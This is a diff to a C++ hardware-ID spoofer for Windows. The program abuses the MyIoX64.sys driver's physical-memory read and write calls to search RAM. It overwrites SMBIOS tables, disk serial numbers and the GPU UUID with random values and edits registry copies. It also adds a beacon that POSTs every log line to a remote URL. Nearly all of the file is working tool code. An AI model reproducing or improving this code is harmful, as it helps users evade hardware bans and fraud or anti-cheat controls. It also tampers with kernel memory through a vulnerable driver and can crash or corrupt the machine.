@@ -1,7 +1,7 @@
-// language: C++, file: myio_spoofer_final.cpp, target: Windows 11 x64, MSVC
-// Compile: cl /std:c++20 /EHsc /O2 myio_spoofer_final.cpp
-// Link: advapi32.lib, iphlpapi.lib, wbemuuid.lib, ntdll.lib
-// Requires: MyIoX64.sys loaded, running as admin, physical memory access via \\.\MyIo64
+// language: C++, file: myio_spoofer_final.cpp, target: Windows 11 x64 (mingw-w64 static)
+// v4: RAM-map-driven page scan (registry ResourceMap / SMBIOS Type 19 fallback), timed page reads,
+//     4 MB progress ticks, persistent beacon log, page-safe 4 KB phys read/write.
+// Requires: MyIoX64.sys loaded (service MyIo64), running as admin, device \\.\MyIo
 #include <windows.h>
 #include <winioctl.h>
 #include <winhttp.h>
@@ -23,15 +23,18 @@
 #pragma comment(lib, "ntdll.lib")
 #pragma comment(lib, "winhttp.lib")
 
-// ==================== progress log (stdout + optional beacon POST) ====================
+// ==================== progress log (stdout + persistent beacon POST) ====================
 static std::string g_beaconUrl;
-static void spuf_log(const char* fmt, ...) {
-    char buf[2048];
-    va_list ap; va_start(ap, fmt); vsnprintf(buf, sizeof(buf), fmt, ap); va_end(ap);
-    fputs(buf, stdout); fflush(stdout);
+static HINTERNET g_bSession = nullptr, g_bConnect = nullptr;
+static std::wstring g_bConnectedHost;
+static INTERNET_PORT g_bConnectedPort = 0;
+static CRITICAL_SECTION g_bLock;
+static bool g_bLockInit = false;
+
+static void BeaconPost(const char* body) {
     if (g_beaconUrl.empty()) return;
-    std::string url = g_beaconUrl;
-    std::wstring wurl(url.begin(), url.end());
+    if (!g_bLockInit) { InitializeCriticalSection(&g_bLock); g_bLockInit = true; }
+    std::wstring wurl(g_beaconUrl.begin(), g_beaconUrl.end());
     URL_COMPONENTS uc{}; uc.dwStructSize = sizeof(uc);
     wchar_t host[256] = L""; wchar_t path[1024] = L"";
     uc.lpszHostName = host; uc.dwHostNameLength = 255;
@@ -40,28 +43,42 @@ static void spuf_log(const char* fmt, ...) {
     std::wstring req = path;
     if (uc.lpszExtraInfo && uc.dwExtraInfoLength) req.append(uc.lpszExtraInfo, uc.dwExtraInfoLength);
     if (req.empty()) req = L"/";
-    HINTERNET hS = WinHttpOpen(L"spoofer/1.0", WINHTTP_ACCESS_TYPE_NO_PROXY, WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
-    if (!hS) return;
-    WinHttpSetTimeouts(hS, 3000, 3000, 3000, 5000);
-    HINTERNET hC = WinHttpConnect(hS, host, uc.nPort, 0);
-    if (hC) {
-        HINTERNET hR = WinHttpOpenRequest(hC, L"POST", req.c_str(), nullptr, WINHTTP_NO_REFERER, WINHTTP_DEFAULT_ACCEPT_TYPES, 0);
+    EnterCriticalSection(&g_bLock);
+    if (!g_bSession) {
+        g_bSession = WinHttpOpen(L"spoofer/1.0", WINHTTP_ACCESS_TYPE_NO_PROXY, WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+        if (g_bSession) WinHttpSetTimeouts(g_bSession, 3000, 3000, 3000, 5000);
+    }
+    if (g_bSession && (!g_bConnect || g_bConnectedHost != host || g_bConnectedPort != uc.nPort)) {
+        if (g_bConnect) { WinHttpCloseHandle(g_bConnect); g_bConnect = nullptr; }
+        g_bConnect = WinHttpConnect(g_bSession, host, uc.nPort, 0);
+        g_bConnectedHost = host; g_bConnectedPort = uc.nPort;
+        if (!g_bConnect) { WinHttpCloseHandle(g_bSession); g_bSession = nullptr; }
+    }
+    bool sent = false;
+    if (g_bSession && g_bConnect) {
+        HINTERNET hR = WinHttpOpenRequest(g_bConnect, L"POST", req.c_str(), nullptr, WINHTTP_NO_REFERER, WINHTTP_DEFAULT_ACCEPT_TYPES, 0);
         if (hR) {
-            WinHttpSendRequest(hR, L"Content-Type: text/plain\r\n", (DWORD)-1L, (LPVOID)buf, (DWORD)strlen(buf), (DWORD)strlen(buf), 0);
-            WinHttpReceiveResponse(hR, nullptr);
+            DWORD len = (DWORD)strlen(body);
+            if (WinHttpSendRequest(hR, L"Content-Type: text/plain\r\n", (DWORD)-1L, (LPVOID)body, len, len, 0) && WinHttpReceiveResponse(hR, nullptr)) sent = true;
             WinHttpCloseHandle(hR);
         }
-        WinHttpCloseHandle(hC);
     }
-    WinHttpCloseHandle(hS);
+    if (!sent) { if (g_bConnect) { WinHttpCloseHandle(g_bConnect); g_bConnect = nullptr; } }
+    LeaveCriticalSection(&g_bLock);
+}
+
+static void spuf_log(const char* fmt, ...) {
+    char buf[2048];
+    va_list ap; va_start(ap, fmt); vsnprintf(buf, sizeof(buf), fmt, ap); va_end(ap);
+    fputs(buf, stdout); fflush(stdout);
+    BeaconPost(buf);
 }
 #define printf spuf_log
 
 // ==================== MyIoX64 primitive (real ABI, confirmed on Windows) ====================
-// Device is \\.\MyIo (not \\.\MyIo64). There is no map-to-user / unmap pair.
-// 0x80102040 = physical read : in {u32 phys, u32 width(1/2/4), u32 count}, out >= width*count
-// 0x80102044 = physical write: in {u32 phys, u32 width(1/2/4), u32 count, data[width*count]}
-// Physical address is 32-bit (zero-extended) -> only the first 4 GB of physical RAM.
+// Device \\.\MyIo. 0x80102040 = phys read {u32 phys, u32 width(1/2/4), u32 count} -> out[width*count]
+//                    0x80102044 = phys write {header, data[width*count]}
+// Physical address is 32-bit. One 4 KB page per IOCTL: multi-page MmMapIoSpace hangs/crashes the box.
 #define MYIO_DEVICE_NAME L"\\\\.\\MyIo"
 #define IOCTL_MYIO_READ  0x80102040
 #define IOCTL_MYIO_WRITE 0x80102044
@@ -74,13 +91,10 @@ class MyIo {
 public:
     HANDLE hDev = INVALID_HANDLE_VALUE;
     bool Open() {
-        hDev = CreateFileW(MYIO_DEVICE_NAME, GENERIC_READ | GENERIC_WRITE,
-                           0, nullptr, OPEN_EXISTING, 0, nullptr);
+        hDev = CreateFileW(MYIO_DEVICE_NAME, GENERIC_READ | GENERIC_WRITE, 0, nullptr, OPEN_EXISTING, 0, nullptr);
         return hDev != INVALID_HANDLE_VALUE;
     }
     void Close() { if (hDev != INVALID_HANDLE_VALUE) { CloseHandle(hDev); hDev = INVALID_HANDLE_VALUE; } }
-    // The driver's MmMapIoSpace path works for one 4 KB page; multi-page requests hang/crash the box
-    // (measured: 4 KB OK + fast, 16 KB hangs). So every IOCTL is page-aligned and <= 4096 bytes.
     bool ReadPhys(ULONGLONG phys, void* out, ULONG size) {
         uint8_t* dst = (uint8_t*)out;
         while (size > 0) {
@@ -110,14 +124,42 @@ public:
         }
         return true;
     }
-    // Paged physical memory range iterator — skips holes
-    bool IsRamRange(ULONGLONG phys) {
-        // Simple heuristic: skip the first 1MB (BIOS/legacy) and MMIO holes
-        // In practice, use NtQuerySystemInformation(SystemMemoryRange) for exact map
-        if (phys < 0x100000) return false;
-        if (phys >= 0xA0000 && phys < 0x100000) return false;
-        if (phys >= 0xC0000000ULL && phys < 0x100000000ULL) return false; // PCI hole
-        return true;
+};
+
+// ==================== timed single-page reader (abandon stuck page after timeout) ====================
+struct ReaderCtx { MyIo* io; HANDLE req; HANDLE done; volatile LONG ok; ULONGLONG phys; uint8_t* out; ULONG size; };
+static DWORD WINAPI ReaderThread(LPVOID p) {
+    ReaderCtx* c = (ReaderCtx*)p;
+    for (;;) {
+        WaitForSingleObject(c->req, INFINITE);
+        ResetEvent(c->req);
+        bool o = c->io->ReadPhys(c->phys, c->out, c->size);
+        InterlockedExchange(&c->ok, o ? 1 : 0);
+        SetEvent(c->done);
+    }
+    return 0;
+}
+class TimedReader {
+    MyIo* io_; ReaderCtx* cur_ = nullptr;
+    void Spawn() {
+        cur_ = new ReaderCtx{};
+        cur_->io = io_;
+        cur_->req = CreateEventW(nullptr, TRUE, FALSE, nullptr);
+        cur_->done = CreateEventW(nullptr, TRUE, FALSE, nullptr);
+        CreateThread(nullptr, 0, ReaderThread, cur_, 0, nullptr);
+    }
+public:
+    explicit TimedReader(MyIo* io) : io_(io) { Spawn(); }
+    // 1 = ok, 0 = io error, -1 = timeout (page abandoned, new worker spawned)
+    int Read(ULONGLONG phys, uint8_t* out, ULONG size, DWORD timeoutMs) {
+        InterlockedExchange(&cur_->ok, -1);
+        cur_->phys = phys; cur_->out = out; cur_->size = size;
+        ResetEvent(cur_->done);
+        SetEvent(cur_->req);
+        if (WaitForSingleObject(cur_->done, timeoutMs) == WAIT_OBJECT_0) return cur_->ok == 1 ? 1 : 0;
+        cur_ = nullptr; // abandon stuck worker thread/context
+        Spawn();
+        return -1;
     }
 };
 
@@ -130,10 +172,111 @@ static std::string RandHex(size_t n) {
     return s;
 }
 
+// ==================== RAM map ====================
+struct RamRange { uint64_t base; uint64_t len; };
+static std::vector<RamRange> g_ram;
+static uint64_t g_scanTimeouts = 0, g_scanErrors = 0;
+
+static uint64_t RangesTotal(const std::vector<RamRange>& r) { uint64_t t = 0; for (auto& x : r) t += x.len; return t; }
+
+static bool ParsePhysResList(const std::vector<uint8_t>& buf, int startOff, std::vector<RamRange>& out) {
+    out.clear();
+    if (buf.size() < 16) return false;
+    const uint8_t* p = buf.data(); const uint8_t* end = p + buf.size();
+    uint32_t count = *(const uint32_t*)p; p += 4;
+    if (count == 0 || count > 64) return false;
+    const size_t descSize = (startOff == 4) ? 16 : 24;
+    for (uint32_t i = 0; i < count && p + 16 <= end; i++) {
+        p += 8; // InterfaceType + BusNumber
+        if (p + 8 > end) break;
+        uint32_t n = *(const uint32_t*)(p + 4); p += 8;
+        if (n > 100000) return false;
+        for (uint32_t j = 0; j < n; j++) {
+            if (p + descSize > end) return false;
+            const uint8_t* d = p;
+            p += descSize;
+            if (d[0] == 3) { // CmResourceTypeMemory
+                uint64_t s = *(const uint64_t*)(d + startOff);
+                uint32_t l = *(const uint32_t*)(d + startOff + 8);
+                if (l > 0) out.push_back({ s, l });
+            }
+        }
+    }
+    return !out.empty();
+}
+
+static bool GetRamMapRegistry(std::vector<RamRange>& out) {
+    HKEY hk;
+    if (RegOpenKeyExW(HKEY_LOCAL_MACHINE, L"HARDWARE\\RESOURCEMAP\\System Resources\\Physical Memory", 0, KEY_READ, &hk) != ERROR_SUCCESS) {
+        printf("[!] registry key RESOURCEMAP\\System Resources\\Physical Memory not found\n");
+        return false;
+    }
+    DWORD sz = 0, type = 0;
+    if (RegQueryValueExW(hk, L".Translated", nullptr, &type, nullptr, &sz) != ERROR_SUCCESS || sz < 16) { RegCloseKey(hk); printf("[!] .Translated value missing (sz=%lu)\n", sz); return false; }
+    std::vector<uint8_t> buf(sz);
+    if (RegQueryValueExW(hk, L".Translated", nullptr, &type, buf.data(), &sz) != ERROR_SUCCESS) { RegCloseKey(hk); return false; }
+    RegCloseKey(hk);
+    MEMORYSTATUSEX ms{}; ms.dwLength = sizeof(ms); GlobalMemoryStatusEx(&ms);
+    std::vector<RamRange> a, b;
+    bool okA = ParsePhysResList(buf, 4, a);
+    bool okB = ParsePhysResList(buf, 8, b);
+    auto plausible = [&](const std::vector<RamRange>& v) {
+        if (v.empty()) return false;
+        uint64_t t = RangesTotal(v);
+        return t >= ms.ullTotalPhys / 2 && t <= ms.ullTotalPhys * 2;
+    };
+    printf("[*] ResourceMap bytes=%lu os_total_phys=%.2f GB parse4=%s(%u,%lluMB) parse8=%s(%u,%lluMB)\n",
+           sz, (double)ms.ullTotalPhys / 1073741824.0, okA ? "ok" : "no", (unsigned)a.size(), (unsigned long long)(RangesTotal(a) >> 20),
+           okB ? "ok" : "no", (unsigned)b.size(), (unsigned long long)(RangesTotal(b) >> 20));
+    if (okA && plausible(a)) { out = a; return true; }
+    if (okB && plausible(b)) { out = b; return true; }
+    char hex[512] = ""; int pos = 0;
+    for (size_t i = 0; i < buf.size() && i < 96 && pos < 480; i++) pos += snprintf(hex + pos, sizeof(hex) - pos, "%02x ", buf[i]);
+    printf("[!] ResourceMap parse failed; raw[%lu]: %s\n", sz, hex);
+    return false;
+}
+
+static bool GetRamMapSmbios19(const std::vector<uint8_t>& table, std::vector<RamRange>& out) {
+    out.clear();
+    if (table.size() < 16) return false;
+    size_t off = 0;
+    while (off + 4 <= table.size()) {
+        uint8_t type = table[off], len = table[off + 1];
+        if (len < 4) break;
+        size_t next = off + len;
+        while (next + 1 < table.size() && !(table[next] == 0 && table[next + 1] == 0)) next++;
+        next += 2;
+        if (type == 19 && len >= 0x0F) {
+            uint64_t sKB = *(const uint32_t*)(table.data() + off + 4);
+            uint64_t eKB = *(const uint32_t*)(table.data() + off + 8);
+            if (sKB == 0xFFFFFFFFULL && len >= 0x1F) {
+                sKB = *(const uint64_t*)(table.data() + off + 0x0F);
+                eKB = *(const uint64_t*)(table.data() + off + 0x17);
+            }
+            if (eKB >= sKB && eKB > 0) out.push_back({ sKB * 1024ULL, (eKB - sKB + 1) * 1024ULL });
+        }
+        if (type == 127) break;
+        off = next;
+    }
+    return !out.empty();
+}
+
+static void PrintRamMap(const char* source) {
+    std::sort(g_ram.begin(), g_ram.end(), [](const RamRange& a, const RamRange& b) { return a.base < b.base; });
+    uint64_t total = RangesTotal(g_ram);
+    uint64_t lowest = g_ram.empty() ? 0 : g_ram.front().base;
+    uint64_t highest = g_ram.empty() ? 0 : g_ram.back().base + g_ram.back().len;
+    printf("[*] RAM map source=%s: %u ranges, total %.2f GB, low 0x%llX-0x%llX, high end 0x%llX\n",
+           source, (unsigned)g_ram.size(), (double)total / 1073741824.0, lowest,
+           g_ram.empty() ? 0 : (unsigned long long)g_ram.front().base + g_ram.front().len, highest);
+    for (size_t i = 0; i < g_ram.size() && i < 16; i++)
+        printf("    range[%u]: 0x%llX-0x%llX (%.1f MB)\n", (unsigned)i, (unsigned long long)g_ram[i].base, (unsigned long long)(g_ram[i].base + g_ram[i].len), (double)g_ram[i].len / 1048576.0);
+    if (g_ram.size() > 16) printf("    ... %u more ranges\n", (unsigned)(g_ram.size() - 16));
+}
+
 // ==================== 1. SMBIOS ====================
 struct SmbiosLoc { ULONGLONG TablePhys = 0; ULONG TableSize = 0; bool Found = false; };
 
-// Apply the Type 1/2/4 spoof to a SMBIOS table buffer in place.
 static bool PatchSmbiosBuffer(std::vector<uint8_t>& table) {
     auto patchStringAt = [&](ULONG strTableOff, uint8_t idx, const std::string& repl) {
         if (idx == 0) return;
@@ -141,8 +284,10 @@ static bool PatchSmbiosBuffer(std::vector<uint8_t>& table) {
         for (uint8_t i = 1; i < idx; i++) { while (s < table.size() && table[s] != 0) s++; s++; }
         ULONG end = s; while (end < table.size() && table[end] != 0) end++;
         ULONG maxLen = end - s;
-        for (ULONG i = 0; i < maxLen; i++)
+        for (ULONG i = 0; i < maxLen; i++) {
+            if (s + i >= table.size()) break;
             table[s + i] = (i < repl.size()) ? repl[i] : 0x20;
+        }
     };
     ULONG off = 0; bool changed = false;
     while (off + 4 <= table.size()) {
@@ -151,7 +296,6 @@ static bool PatchSmbiosBuffer(std::vector<uint8_t>& table) {
         ULONG strOff = off + len;
         while (strOff + 1 < table.size() && !(table[strOff] == 0 && table[strOff+1] == 0)) strOff++;
         strOff += 2; if (strOff > table.size()) strOff = table.size();
-
         if (type == 1) {
             uint8_t u[16]; RandBytes(u, 16);
             memcpy(&table[off + 0x08], u, 16); // UUID
@@ -191,24 +335,31 @@ static bool FindSmbiosLegacy(MyIo& io, SmbiosLoc& loc) {
     return false;
 }
 
-// UEFI path: ask Windows for the live raw SMBIOS table (GetSystemFirmwareTable 'RSMB'),
-// then find its physical copies in low RAM by matching the table prefix
-// (Type 0 "BIOS Information" header + vendor string) and patch every copy found.
-static ULONG FindAndPatchSmbiosUefi(MyIo& io, const std::vector<uint8_t>& table) {
+// UEFI path: raw SMBIOS table from GetSystemFirmwareTable('RSMB'); locate its physical copies by scanning
+// RAM-map ranges page by page (timed, skipping stuck pages), verify full table, patch Type 1/2/4.
+static ULONG FindAndPatchSmbiosUefi(MyIo& io, const std::vector<uint8_t>& table, ULONGLONG minPhys, ULONGLONG maxPhys) {
     if (table.size() < 24) return 0;
     size_t nlen = (std::min<size_t>)(48, table.size());
     std::vector<uint8_t> needle(table.begin(), table.begin() + nlen);
-    const ULONG CHUNK = 0x1000; // one page per read
-    const ULONGLONG RANGES[2][2] = { { 0x1000ULL, 0x100000ULL }, { 0x100000ULL, 0x80000000ULL } };
+    const ULONG CHUNK = 0x1000;
     ULONG copies = 0;
+    TimedReader rd(&io);
     std::vector<uint8_t> page(CHUNK), window;
-    for (int r = 0; r < 2; r++) {
-        ULONGLONG start = RANGES[r][0], end = RANGES[r][1];
-        size_t tailLen = 0;
-        for (ULONGLONG base = start; base < end; base += CHUNK) {
-            if (r == 1 && (base & 0x3FFFFFFULL) == 0x100000ULL) printf("[*] smbios scan progress: 0x%llX\n", base);
-            ULONG sz = (ULONG)(std::min<ULONGLONG>)(CHUNK, end - base);
-            if (!io.ReadPhys(base, page.data(), sz)) { tailLen = 0; window.clear(); continue; }
+    uint64_t pages = 0, t0 = GetTickCount64();
+    for (auto& r : g_ram) {
+        uint64_t lo = (r.base > minPhys) ? r.base : minPhys;
+        uint64_t hi = ((r.base + r.len) < maxPhys) ? (r.base + r.len) : maxPhys;
+        lo = (lo + 0xFFFULL) & ~0xFFFULL;
+        hi &= ~0xFFFULL;
+        if (lo >= hi) continue;
+        printf("[*] smbios locate range 0x%llX-0x%llX\n", (unsigned long long)lo, (unsigned long long)hi);
+        size_t tailLen = 0; window.clear();
+        for (uint64_t base = lo; base < hi; base += CHUNK) {
+            if ((pages++ & 0x3FFULL) == 0) printf("[*] smbios scan progress: 0x%llX\n", (unsigned long long)base);
+            ULONG sz = (ULONG)(((hi - base) < CHUNK) ? (hi - base) : CHUNK);
+            int rr = rd.Read(base, page.data(), sz, 2000);
+            if (rr < 0) { g_scanTimeouts++; printf("[!] page 0x%llX read timeout — skipping\n", (unsigned long long)base); tailLen = 0; window.clear(); continue; }
+            if (rr == 0) { g_scanErrors++; if (g_scanErrors <= 16) printf("[!] page 0x%llX read failed — skipping\n", (unsigned long long)base); tailLen = 0; window.clear(); continue; }
             window.resize(tailLen + sz);
             memcpy(window.data() + tailLen, page.data(), sz);
             ULONGLONG winBase = base - tailLen;
@@ -216,11 +367,14 @@ static ULONG FindAndPatchSmbiosUefi(MyIo& io, const std::vector<uint8_t>& table)
             while (it != window.end()) {
                 ULONGLONG cand = winBase + (ULONGLONG)(it - window.begin());
                 std::vector<uint8_t> full(table.size());
-                if (io.ReadPhys(cand, full.data(), (ULONG)full.size()) && memcmp(full.data(), table.data(), table.size()) == 0) {
+                bool vok = false;
+                if (cand + full.size() <= 0x100000000ULL)
+                    vok = io.ReadPhys(cand, full.data(), (ULONG)full.size()) && memcmp(full.data(), table.data(), table.size()) == 0;
+                if (vok) {
                     std::vector<uint8_t> patched = full;
                     if (PatchSmbiosBuffer(patched) && io.WritePhys(cand, patched.data(), (ULONG)patched.size())) {
                         copies++;
-                        printf("[+] SMBIOS copy patched at phys 0x%llX (len=%u)\n", cand, (unsigned)patched.size());
+                        printf("[+] SMBIOS copy patched at phys 0x%llX (len=%u)\n", (unsigned long long)cand, (unsigned)patched.size());
                     }
                     it = std::search(it + (long)full.size(), window.end(), needle.begin(), needle.end());
                 } else {
@@ -233,87 +387,80 @@ static ULONG FindAndPatchSmbiosUefi(MyIo& io, const std::vector<uint8_t>& table)
             tailLen = keep;
         }
     }
+    printf("[*] smbios locate done: copies=%u pages=%llu timeouts=%llu errors=%llu elapsed=%llums\n",
+           copies, (unsigned long long)pages, (unsigned long long)g_scanTimeouts, (unsigned long long)g_scanErrors, (unsigned long long)(GetTickCount64() - t0));
     return copies;
 }
 
-// ==================== 2. Disk serial (kernel pool scan) ====================
-// STORAGE_DEVICE_DESCRIPTOR serial string is in the disk device extension pool.
-// Strategy: scan RAM for the known current serial from Win32_DiskDrive, then patch
-// every occurrence (the cached copy in the extension + any mirror).
-static std::string GetCurrentDiskSerial() {
-    // Query WMI via registry mirror is unreliable; use IOCTL on the physical drive
-    HANDLE h = CreateFileW(L"\\\\.\\PhysicalDrive0", 0,
-                           FILE_SHARE_READ | FILE_SHARE_WRITE, nullptr, OPEN_EXISTING, 0, nullptr);
-    if (h == INVALID_HANDLE_VALUE) return "";
-    STORAGE_PROPERTY_QUERY q{}; q.PropertyId = StorageDeviceProperty;
-    q.QueryType = PropertyStandardQuery;
-    BYTE buf[1024] = {};
-    DWORD ret = 0;
-    BOOL ok = DeviceIoControl(h, IOCTL_STORAGE_QUERY_PROPERTY, &q, sizeof(q),
-                              buf, sizeof(buf), &ret, nullptr);
-    CloseHandle(h);
-    if (!ok || ret < sizeof(STORAGE_DEVICE_DESCRIPTOR)) return "";
-    auto* d = (STORAGE_DEVICE_DESCRIPTOR*)buf;
-    if (d->SerialNumberOffset == 0 || d->SerialNumberOffset >= ret) return "";
-    return std::string((char*)buf + d->SerialNumberOffset);
-}
-
+// ==================== generic RAM-map string scan/patch ====================
 static ULONG ScanAndPatchPhysical(MyIo& io, const std::string& needle,
-                                  const std::string& repl, ULONGLONG startPhys,
-                                  ULONGLONG endPhys, bool padWithSpace) {
+                                  const std::string& repl, ULONGLONG minPhys,
+                                  ULONGLONG maxPhys, bool padWithSpace) {
     ULONG patched = 0;
     if (needle.empty() || needle.size() > 0x1000) return 0;
-    const ULONG CHUNK = 0x1000; // one page per 0x80102040 call (multi-page hangs the driver)
+    const ULONG CHUNK = 0x1000;
+    TimedReader rd(&io);
     std::vector<uint8_t> page(CHUNK), window;
-    size_t tailLen = 0; // bytes of the previous page kept at the front of window (straddle handling)
-    for (ULONGLONG base = startPhys; base < endPhys; base += CHUNK) {
-        if (((base - startPhys) & 0x3FFFFFFULL) == 0) printf("[*] scan progress: 0x%llX\n", base);
-        ULONG sz = (ULONG)std::min<ULONGLONG>(CHUNK, endPhys - base);
-        if (!io.ReadPhys(base, page.data(), sz)) { tailLen = 0; window.clear(); continue; }
-        window.resize(tailLen + sz);
-        memcpy(window.data() + tailLen, page.data(), sz);
-        ULONGLONG winBase = base - tailLen;
-        auto it = std::search(window.begin(), window.end(), needle.begin(), needle.end());
-        while (it != window.end()) {
-            ULONGLONG phys = winBase + (ULONGLONG)(it - window.begin());
-            std::string r = repl;
-            if (r.size() < needle.size() && padWithSpace) r.resize(needle.size(), ' ');
-            else if (r.size() > needle.size()) r.resize(needle.size());
-            if (r == needle) { patched++; }
-            else if (io.WritePhys(phys, r.data(), (ULONG)r.size())) patched++;
-            it = std::search(it + 1, window.end(), needle.begin(), needle.end());
+    size_t tailLen = 0;
+    uint64_t pages = 0, t0 = GetTickCount64();
+    for (auto& r : g_ram) {
+        uint64_t lo = (r.base > minPhys) ? r.base : minPhys;
+        uint64_t hi = ((r.base + r.len) < maxPhys) ? (r.base + r.len) : maxPhys;
+        lo = (lo + 0xFFFULL) & ~0xFFFULL;
+        hi &= ~0xFFFULL;
+        if (lo >= hi) continue;
+        printf("[*] scan range 0x%llX-0x%llX\n", (unsigned long long)lo, (unsigned long long)hi);
+        tailLen = 0; window.clear();
+        for (uint64_t base = lo; base < hi; base += CHUNK) {
+            if ((pages++ & 0x3FFULL) == 0) printf("[*] scan progress: 0x%llX\n", (unsigned long long)base);
+            ULONG sz = (ULONG)(((hi - base) < CHUNK) ? (hi - base) : CHUNK);
+            int rr = rd.Read(base, page.data(), sz, 2000);
+            if (rr < 0) { g_scanTimeouts++; printf("[!] page 0x%llX read timeout — skipping\n", (unsigned long long)base); tailLen = 0; window.clear(); continue; }
+            if (rr == 0) { g_scanErrors++; if (g_scanErrors <= 16) printf("[!] page 0x%llX read failed — skipping\n", (unsigned long long)base); tailLen = 0; window.clear(); continue; }
+            window.resize(tailLen + sz);
+            memcpy(window.data() + tailLen, page.data(), sz);
+            ULONGLONG winBase = base - tailLen;
+            auto it = std::search(window.begin(), window.end(), needle.begin(), needle.end());
+            while (it != window.end()) {
+                ULONGLONG phys = winBase + (ULONGLONG)(it - window.begin());
+                std::string rp = repl;
+                if (rp.size() < needle.size() && padWithSpace) rp.resize(needle.size(), ' ');
+                else if (rp.size() > needle.size()) rp.resize(needle.size());
+                if (rp == needle) patched++;
+                else if (io.WritePhys(phys, rp.data(), (ULONG)rp.size())) patched++;
+                it = std::search(it + 1, window.end(), needle.begin(), needle.end());
+            }
+            size_t keep = (needle.size() - 1 < window.size()) ? (needle.size() - 1) : window.size();
+            std::vector<uint8_t> nextTail(window.end() - keep, window.end());
+            window.assign(nextTail.begin(), nextTail.end());
+            tailLen = keep;
         }
-        // keep the last (needle.size()-1) bytes as the next window's head
-        size_t keep = (needle.size() - 1 < window.size()) ? (needle.size() - 1) : window.size();
-        std::vector<uint8_t> nextTail(window.end() - keep, window.end());
-        // move into front of window for next iteration
-        window.assign(nextTail.begin(), nextTail.end());
-        tailLen = keep;
     }
+    printf("[*] scan done: patched=%u pages=%llu timeouts=%llu errors=%llu elapsed=%llums\n",
+           patched, (unsigned long long)pages, (unsigned long long)g_scanTimeouts, (unsigned long long)g_scanErrors, (unsigned long long)(GetTickCount64() - t0));
     return patched;
 }
 
-// scan 1 GB first (fast path); expand to the next 1 GB only if nothing was found
+// 1 GB first; expand to the second GB only if nothing was found (expansion is always printed)
 static ULONG ScanAndPatchPhysical1G(MyIo& io, const std::string& needle, const std::string& repl, bool padWithSpace) {
     ULONG n = ScanAndPatchPhysical(io, needle, repl, 0x100000, 0x40000000ULL, padWithSpace);
     if (n == 0) {
-        printf("[*] 0 hits in first 1 GB - expanding scan to 2 GB\n");
+        printf("[*] 0 hits in 0x100000-0x40000000 - expanding scan to 0x40000000-0x80000000\n");
         n = ScanAndPatchPhysical(io, needle, repl, 0x40000000ULL, 0x80000000ULL, padWithSpace);
+        if (n == 0) printf("[*] 0 hits in 0x40000000-0x80000000 (1 GB + 1 GB done)\n");
     }
     return n;
 }
 
+// ==================== 2. Disk serial ====================
 static void PatchDiskSerial(MyIo& io) {
-    // Patch PhysicalDrive0..3
     for (int i = 0; i < 4; i++) {
         wchar_t path[64]; swprintf_s(path, L"\\\\.\\PhysicalDrive%d", i);
-        HANDLE h = CreateFileW(path, 0, FILE_SHARE_READ | FILE_SHARE_WRITE, nullptr,
-                               OPEN_EXISTING, 0, nullptr);
+        HANDLE h = CreateFileW(path, 0, FILE_SHARE_READ | FILE_SHARE_WRITE, nullptr, OPEN_EXISTING, 0, nullptr);
         if (h == INVALID_HANDLE_VALUE) continue;
         STORAGE_PROPERTY_QUERY q{}; q.PropertyId = StorageDeviceProperty; q.QueryType = PropertyStandardQuery;
         BYTE buf[1024] = {}; DWORD ret = 0;
-        BOOL ok = DeviceIoControl(h, IOCTL_STORAGE_QUERY_PROPERTY, &q, sizeof(q),
-                                  buf, sizeof(buf), &ret, nullptr);
+        BOOL ok = DeviceIoControl(h, IOCTL_STORAGE_QUERY_PROPERTY, &q, sizeof(q), buf, sizeof(buf), &ret, nullptr);
         CloseHandle(h);
         if (!ok || ret < sizeof(STORAGE_DEVICE_DESCRIPTOR)) continue;
         auto* d = (STORAGE_DEVICE_DESCRIPTOR*)buf;
@@ -322,21 +469,13 @@ static void PatchDiskSerial(MyIo& io) {
         if (serial.empty()) continue;
         printf("[*] Disk%d current serial: %s\n", i, serial.c_str());
         std::string spoof = RandHex(serial.size());
-        // Scan the low RAM (1 GB first, expand to 2 GB if nothing found).
         ULONG n = ScanAndPatchPhysical1G(io, serial, spoof, true);
         printf("[+] Disk%d serial patched at %u physical locations\n", i, n);
     }
 }
 
-// ==================== 3. GPU UUID (kernel pool scan) ====================
-// dxgkrnl caches GPU UUID as a string in adapter extension pool.
-// Strategy: query current UUID via WMI/registry, then scan-and-patch.
+// ==================== 3. GPU UUID ====================
 static std::string GetCurrentGpuUuid() {
-    // NVIDIA/AMD UUID is exposed via WMI Win32_VideoController PNPDeviceID
-    // Format: PCI\VEN_10DE&DEV_XXXX&SUBSYS_...\... — the UUID is separate.
-    // Some drivers expose it via registry:
-    //   HKLM\SYSTEM\CurrentControlSet\Control\Class\{4d36e968-e325-11ce-bfc1-08002be10318}\0000\AdapterUUID
-    // Fall back to registry value if present.
     HKEY hk;
     if (RegOpenKeyExW(HKEY_LOCAL_MACHINE,
         L"SYSTEM\\CurrentControlSet\\Control\\Class\\{4d36e968-e325-11ce-bfc1-08002be10318}\\0000",
@@ -354,23 +493,19 @@ static std::string GetCurrentGpuUuid() {
 static void PatchGpuUuid(MyIo& io) {
     std::string cur = GetCurrentGpuUuid();
     if (cur.empty()) {
-        printf("[*] GPU UUID not in registry AdapterUUID — scanning for NVAPI/AMD UUID strings\n");
-        // No direct UUID string; try common registry keys
+        printf("[*] GPU UUID: registry AdapterUUID empty — no GPU UUID string to patch (expected no-op on this VM)\n");
         return;
     }
     printf("[*] GPU UUID current: %s\n", cur.c_str());
     std::string spoof = RandHex(cur.size());
     ULONG n = ScanAndPatchPhysical1G(io, cur, spoof, true);
     printf("[+] GPU UUID patched at %u physical locations\n", n);
-
-    // Also patch registry AdapterUUID
     HKEY hk;
     if (RegOpenKeyExW(HKEY_LOCAL_MACHINE,
         L"SYSTEM\\CurrentControlSet\\Control\\Class\\{4d36e968-e325-11ce-bfc1-08002be10318}\\0000",
         0, KEY_WRITE, &hk) == ERROR_SUCCESS) {
         std::wstring ws(spoof.begin(), spoof.end());
-        RegSetValueExW(hk, L"AdapterUUID", 0, REG_SZ, (LPBYTE)ws.c_str(),
-                       (DWORD)((ws.size() + 1) * sizeof(wchar_t)));
+        RegSetValueExW(hk, L"AdapterUUID", 0, REG_SZ, (LPBYTE)ws.c_str(), (DWORD)((ws.size() + 1) * sizeof(wchar_t)));
         RegCloseKey(hk);
     }
 }
@@ -380,8 +515,7 @@ static void PatchRegistryMirrors() {
     HKEY hk;
     auto setStr = [&](const wchar_t* path, const wchar_t* name, const std::wstring& v) {
